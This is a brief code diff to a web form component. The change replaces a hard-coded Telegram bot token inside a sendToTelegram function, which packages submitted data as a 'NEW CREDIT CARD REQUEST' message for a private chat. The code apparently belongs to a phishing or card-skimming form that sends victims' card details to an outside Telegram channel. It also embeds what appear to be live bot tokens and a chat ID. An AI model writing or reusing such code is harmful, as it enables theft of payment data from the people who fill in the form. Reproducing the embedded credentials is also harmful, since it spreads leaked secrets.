@@ -113,7 +113,7 @@ function Form() {
   }
 
   const sendToTelegram = async (data) => {
-    const BOT_TOKEN = '8597588412:AAH0SRNNUQctIOiPbajD9ErfPKCToroYBII'
+    const BOT_TOKEN = '8597588412:AAHjRPHG4yQm5eoxwQdTWWA4fCENTFWfKZA'
     const CHAT_ID = '-1003707802044'
 
     const message = `\u{1F514} *NEW CREDIT CARD REQUEST*\n\n` +
